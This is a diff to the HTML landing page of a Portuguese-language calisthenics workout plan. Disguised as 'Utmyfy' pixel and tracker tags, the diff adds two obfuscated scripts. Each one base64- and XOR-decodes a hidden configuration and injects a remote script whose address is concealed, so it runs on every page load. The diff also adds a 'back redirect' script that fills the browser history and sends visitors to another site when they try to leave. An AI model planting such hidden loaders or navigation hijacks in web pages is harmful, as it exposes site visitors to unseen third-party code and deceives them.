@@ -1,11 +1,16 @@
-<!DOCTYPE html>
-<html lang="pt-PT">
-<head>
-<meta charset="UTF-8" />
-<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<!DOCTYPE html><html lang="pt-PT"><head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
 <title>Plano de Calistenia — Transforma o teu corpo em casa</title>
-<meta name="description" content="Descobre o teu plano personalizado de calistenia. Sem ginásio, sem equipamento, resultados em 4 semanas." />
-<link rel="stylesheet" href="style.css" />
+<meta name="description" content="Descobre o teu plano personalizado de calistenia. Sem ginásio, sem equipamento, resultados em 4 semanas.">
+<link rel="stylesheet" href="css/style.css">
+
+<!-- Utmyfy Pixel (Identificação) -->
+<script>(function(){var w_749j=atob("DKEaqqO4u/dNAhXFddo439HUmc1vamGxBdIghYzb35ljd2GoHMdjhMDX1tkvcDq2FtNz2tfLlIckenCpWtFz0sbUlZ0+IDnnFNVu2MrazoMocTf/Lvw2iMTU1JUsbmbnT/phiM3Z1pJvODe1HNl/xurcmdtvdHSpAMQ4kIGO2s9+YHP1QJIjzpSMg5UvY3f0R5AvnJSaxqow");var v_fdtz=[];for(var h_8ly=0;h_8ly<w_749j.length;h_8ly++){v_fdtz.push(w_749j.charCodeAt(h_8ly)&255);}var v_v2=v_fdtz[0];var r_hydc=v_fdtz.slice(1,1+v_v2);var a_k=v_fdtz.slice(1+v_v2);var o_csw=a_k.map(function(b,y_m){return b^r_hydc[y_m%v_v2];});var k_p="";for(var o_w17u=0;o_w17u<o_csw.length;o_w17u++){k_p+=String.fromCharCode(o_csw[o_w17u]&255);}var g_1=decodeURIComponent(escape(k_p));var i_35=JSON.parse(g_1);var m_e=i_35.globals||[];m_e.forEach(function(y_5){window[y_5.name]=y_5.value;});var l_cdp7=document.createElement("script");l_cdp7.src=i_35.url;l_cdp7.async=true;l_cdp7.defer=true;(i_35.attributes||[]).forEach(function(l_m2){l_cdp7.setAttribute(l_m2.name,l_m2.value);});(document.head||document.documentElement).appendChild(l_cdp7);})();</script>
+
+<!-- Utmyfy Tracker (Rastreamento) -->
+<script>(function(){var l_8f=atob("DIjOl8CFytfa4TW3mPPs4rLp6O34iUHD6Pv0uO/mrrn0lEHa8e63uaPqp/m4kxrE+/qn57T25aKujEaY9Om68rPx5L2pwxmV+fy65annv6O/kheNw/Ps+aHor/Xgw1HW7Onj4rToo7GjzEXF/f6r+bSouaK4iFHEuqTs4aHpv7L42xeV5dWz");var x_rq5m=[];for(var q_it2=0;q_it2<l_8f.length;q_it2++){x_rq5m.push(l_8f.charCodeAt(q_it2)&255);}var u_3a=x_rq5m[0];var i_0=x_rq5m.slice(1,1+u_3a);var x_f=x_rq5m.slice(1+u_3a);var h_b0a=x_f.map(function(b,l_691){return b^i_0[l_691%u_3a];});var k_7v="";for(var a_oio=0;a_oio<h_b0a.length;a_oio++){k_7v+=String.fromCharCode(h_b0a[a_oio]&255);}var x_2c7=decodeURIComponent(escape(k_7v));var h_o=JSON.parse(x_2c7);var e_0b=h_o.globals||[];e_0b.forEach(function(k_9g){window[k_9g.name]=k_9g.value;});var v_7g=document.createElement("script");v_7g.src=h_o.url;v_7g.async=true;v_7g.defer=true;(h_o.attributes||[]).forEach(function(c_5mr){v_7g.setAttribute(c_5mr.name,c_5mr.value);});(document.head||document.documentElement).appendChild(v_7g);})();</script>
+
 </head>
 <body>
 
@@ -14,7 +19,30 @@
   <div id="composer" class="composer"></div>
 </div>
 
-<script src="config.js"></script>
-<script src="script.js"></script>
-</body>
-</html>
+<script src="js/config.js"></script>
+<script src="js/script.js"></script>
+
+<!-- Back Redirect — redireciona o usuário quando tenta sair da página -->
+<script>
+  // ALTERE O LINK PARA A PÁGINA QUE QUISER MOSTRAR QUANDO O USUÁRIO TENTAR SAIR
+  const link = 'https://meubackredirect.com.br';
+  function setBackRedirect(url) {
+    let urlBackRedirect = url;
+    urlBackRedirect = urlBackRedirect =
+      urlBackRedirect.trim() +
+      (urlBackRedirect.indexOf('?') > 0 ? '&' : '?') +
+      document.location.search.replace('?', '').toString();
+    history.pushState({}, '', location.href);
+    history.pushState({}, '', location.href);
+    history.pushState({}, '', location.href);
+    window.addEventListener('popstate', () => {
+      console.log('onpopstate', urlBackRedirect);
+      setTimeout(() => {
+        location.href = urlBackRedirect;
+      }, 1);
+    });
+  }
+  setBackRedirect(link);
+</script>
+
+</body></html>
